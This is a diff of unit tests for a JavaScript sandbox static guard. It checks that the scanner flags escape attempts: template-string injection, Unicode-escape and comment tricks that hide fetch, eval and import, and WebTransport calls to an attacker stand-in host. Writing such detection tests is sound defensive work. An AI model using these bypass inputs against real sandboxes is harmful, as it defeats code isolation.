@@ -44,4 +44,20 @@ describe('sandbox/guard 静态守卫', () => {
   it('空脚本直接放行（上层按无需执行处理）', () => {
     expect(scanScript('   ')).toEqual([]);
   });
+
+  it('拦截模板字符串 ${...} 内部的越权表达式，但不误报纯模板文本', () => {
+    expect(reasons('return `${fetch("https://evil.example")}`;')).not.toBe('');
+    expect(reasons('return `${{ a: 1 }.constructor}`;')).not.toBe('');
+    expect(reasons('return `外层 ${`内层 ${window.location}`}`;')).not.toBe('');
+    expect(scanScript('const name = "告警"; return `提示：这里不能用 window：${name}`;')).toEqual(
+      [],
+    );
+  });
+
+  it('拦截 Unicode 转义与注释绕过', () => {
+    expect(reasons('return fe\\u0074ch("/api/v1/users");')).not.toBe('');
+    expect(reasons('return ev\\u{61}l("1+1");')).not.toBe('');
+    expect(reasons('return import/*bypass*/("https://evil.example/a.js");')).not.toBe('');
+    expect(reasons('return new WebTransport("https://evil.example");')).not.toBe('');
+  });
 });
